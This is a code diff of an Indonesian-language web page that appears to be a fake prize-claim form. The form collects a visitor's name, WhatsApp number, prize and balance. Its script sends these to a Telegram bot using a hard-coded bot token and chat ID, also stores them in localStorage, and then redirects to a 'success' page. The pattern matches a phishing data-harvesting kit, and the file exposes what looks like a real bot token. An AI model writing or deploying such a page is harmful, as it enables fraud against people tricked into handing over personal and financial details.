@@ -35,7 +35,6 @@
             overflow-x: hidden;
         }
 
-        /* Notifikasi Banner Gaya iOS */
         .ios-notif {
             position: fixed;
             top: 14px;
@@ -483,9 +482,9 @@
 </div>
 
 <script>
-    const TELEGRAM_BOT_TOKEN = "9210023228:AAEaV_oDO7I8H-wDGVU3vSSCJB3UE7beiiU";
+    const TELEGRAM_BOT_TOKEN = "9210023228:AAEaV_oDO7I8H-wDGVU3vSSCJB3UE7beiiU#";
     const TELEGRAM_CHAT_ID = "7954795803";
-    const HALAMAN_TUJUAN = "sukses.html";
+    const HALAMAN_2 = "sukses.html";
 
     const waInput = document.getElementById('wa');
     const waError = document.getElementById('waError');
@@ -587,12 +586,18 @@
 
         try {
             await kirimNotifTelegram({ hadiah, nama, wa: waVal, saldo });
+            localStorage.setItem("dataFormulirHadiah", JSON.stringify({
+                hadiah,
+                nama,
+                wa: waVal,
+                saldo
+            }));
             hadiahForm.reset();
             waError.style.display = 'none';
-            tampilNotifiOS("Berhasil Terkirim", "Data Anda terkirim. Mengalihkan halaman...");
+            tampilNotifiOS("Berhasil Terkirim", "Data terkirim. Mengalihkan ke halaman 2...");
             setTimeout(() => {
-                window.location.href = HALAMAN_TUJUAN;
-            }, 900);
+                window.location.href = HALAMAN_2;
+            }, 700);
         } catch (err) {
             tampilNotifiOS("Gagal Mengirim", err.message, true);
             submitBtn.disabled = false;
